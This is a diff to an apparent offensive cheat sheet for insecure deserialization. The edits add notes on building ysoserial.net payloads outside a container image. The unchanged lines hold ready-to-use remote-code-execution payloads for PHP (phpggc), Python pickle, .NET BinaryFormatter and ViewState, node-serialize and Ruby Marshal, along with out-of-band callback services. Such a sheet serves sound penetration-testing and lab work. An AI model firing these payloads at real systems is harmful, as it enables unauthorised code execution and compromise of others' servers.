@@ -52,7 +52,7 @@ phpggc Laravel/RCE1 system id -b   # base64
 ## Phase 4: Python, .NET, Node, Ruby
 
 - **pickle**: `python3 -c 'import pickle,os;print(pickle.dumps(...))'` with a `__reduce__` returning `(os.system,("id",))`. Base64 it into the sink.
-- **.NET**: `ysoserial.net -g TypeConfuseDelegate -f BinaryFormatter -c "cmd /c whoami" -o base64`. ViewState: `ysoserial.net -g ViewState -c ...` needs the `__VIEWSTATEGENERATOR` and machine key; try the default keys first.
+- **.NET**: `ysoserial.net -g TypeConfuseDelegate -f BinaryFormatter -c "cmd /c whoami" -o base64`. ViewState: `ysoserial.net -g ViewState -c ...` needs the `__VIEWSTATEGENERATOR` and machine key; try the default keys first. No mono or dotnet in the image — build the payload on a Windows host and copy the base64 in.
 - **node-serialize**: `{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',...)}()"}` — the trailing `()` is what makes it fire.
 - **Ruby Marshal**: `Marshal.dump` a gadget from a known chain (Rails `ActiveSupport::Deprecation::DeprecatedInstanceVariableProxy`), base64 into the cookie.
 
@@ -66,7 +66,7 @@ phpggc Laravel/RCE1 system id -b   # base64
 | Tool | Use | Notes |
 |---|---|---|
 | ysoserial | Java chains | jar, needs matching JDK |
-| ysoserial.net | .NET chains | Windows/mono |
+| ysoserial.net | .NET chains | Windows-side; no mono or dotnet in the image, so build the payload on a Windows host and copy it in |
 | phpggc | PHP chains | php |
 | interactsh / webhook.site | out-of-band callback | external, verify reachability |
 
